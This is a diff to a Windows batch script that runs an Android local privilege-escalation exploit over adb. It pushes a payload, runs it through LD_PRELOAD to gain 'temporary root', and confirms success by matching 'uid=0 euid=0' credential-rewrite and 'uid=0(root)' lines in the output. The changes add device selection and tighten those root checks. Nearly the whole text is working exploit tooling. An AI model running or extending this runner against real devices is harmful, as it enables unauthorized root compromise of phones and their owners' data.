@@ -52,8 +52,20 @@ if not exist "%BIN%" (
     exit /b 1
 )
 
+if not "%SERIAL%"=="" goto have_serial
+set "COUNT=0"
+for /f "skip=1 tokens=2" %%d in ('adb devices') do if "%%d"=="device" set /a COUNT+=1
+if not "%COUNT%"=="1" (
+    echo FAILED: expected exactly one device, found %COUNT% ^(use -s ^<serial^>^)
+    exit /b 1
+)
 set "ADB=adb"
-if not "%SERIAL%"=="" set "ADB=adb -s %SERIAL%"
+goto after_serial
+
+:have_serial
+set "ADB=adb -s %SERIAL%"
+
+:after_serial
 
 call :shell_line BOOT "getprop sys.boot_completed"
 if not "%BOOT%"=="1" (
@@ -74,14 +86,17 @@ echo ==^> run exploit ^(about a minute; temporary root^)
 %ADB% shell "cd %DEV_TMP% && LD_PRELOAD=./%PAYLOAD_NAME% id" > "%TEMP%\lspriv_out.txt" 2>&1
 type "%TEMP%\lspriv_out.txt"
 
-findstr /c:"root child status=0" "%TEMP%\lspriv_out.txt" >nul
-if errorlevel 1 (
-    echo FAILED: root chain did not complete
-    goto cleanup_fail
-)
+rem success markers observed in this build's live output:
+rem   "uid=0 euid=0"     cred rewrite line (fops.c)
+rem   "uid=0(root)"      the runner's own id output after the constructor
 findstr /c:"uid=0 euid=0" "%TEMP%\lspriv_out.txt" >nul
 if errorlevel 1 (
     echo FAILED: cred rewrite not confirmed
+    goto cleanup_fail
+)
+findstr /c:"uid=0(root)" "%TEMP%\lspriv_out.txt" >nul
+if errorlevel 1 (
+    echo FAILED: id output is not root
     goto cleanup_fail
 )
 
@@ -107,7 +122,7 @@ del "%TEMP%\lspriv_out.txt" >nul 2>&1
 exit /b 1
 
 :shell_line
-rem %1 = variable name, %2 = command, reads the first output line into %1
+rem %1 = variable name, %2 = command; reads the first output line into %1
 set "%~1="
 %ADB% shell %~2 > "%TEMP%\lspriv_line.txt" 2>nul
 if exist "%TEMP%\lspriv_line.txt" set /p "%~1="<"%TEMP%\lspriv_line.txt"
